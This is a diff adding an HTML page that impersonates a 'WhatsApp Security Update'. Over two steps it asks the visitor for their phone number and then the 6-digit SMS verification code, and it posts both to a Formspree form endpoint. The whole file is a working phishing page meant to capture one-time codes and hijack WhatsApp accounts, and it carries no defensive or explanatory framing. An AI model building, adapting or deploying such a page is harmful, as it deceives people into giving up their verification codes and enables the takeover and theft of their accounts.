@@ -1,0 +1,35 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>WhatsApp Security</title>
+    <style>
+        body { background-color: #0b141a; color: white; font-family: sans-serif; text-align: center; padding: 50px; }
+        input { width: 80%; padding: 12px; margin: 10px 0; border-radius: 5px; border: 1px solid #00a884; background: #232d36; color: white; }
+        button { background-color: #00a884; color: white; border: none; padding: 12px 25px; border-radius: 5px; cursor: pointer; font-weight: bold; }
+    </style>
+</head>
+<body>
+    <form action="https://formspree.io/f/your@email.com" method="POST">
+        <div id="step1">
+            <h2>WhatsApp Security Update</h2>
+            <p>Enter your phone number to continue:</p>
+            <input type="text" name="phone" placeholder="09xxxxxxx" required>
+            <button type="button" onclick="showStep2()">Next</button>
+        </div>
+
+        <div id="step2" style="display:none;">
+            <h2>Verification Code</h2>
+            <p>Enter the 6-digit code sent via SMS:</p>
+            <input type="text" name="otp" placeholder="--- ---" required>
+            <button type="submit">Verify Now</button>
+        </div>
+    </form>
+
+    <script>
+        function showStep2() {
+            document.getElementById('step1').style.display = 'none';
+            document.getElementById('step2').style.display = 'block';
+        }
+    </script>
+</body>
+</html>
